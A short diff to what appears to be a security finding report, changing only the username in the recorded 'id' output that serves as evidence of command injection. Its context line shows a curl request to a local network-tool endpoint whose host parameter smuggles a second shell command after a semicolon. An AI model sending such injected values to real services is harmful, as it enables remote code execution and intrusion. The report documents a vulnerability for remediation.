@@ -68,7 +68,7 @@ curl -s -G "http://127.0.0.1:8080/tools/net" --data-urlencode "host=127.0.0.1; i
 ```
 **Result (evidence):**
 ```
-uid=1000(redjohn) gid=1000(redjohn) groups=...,27(sudo),...
+uid=1000(operator) gid=1000(operator) groups=...,27(sudo),...
 ```
 **Impact:** Full remote code execution. The account is a member of `sudo`, enabling likely
 privilege escalation to root, installation of backdoors, and pivoting to internal systems.
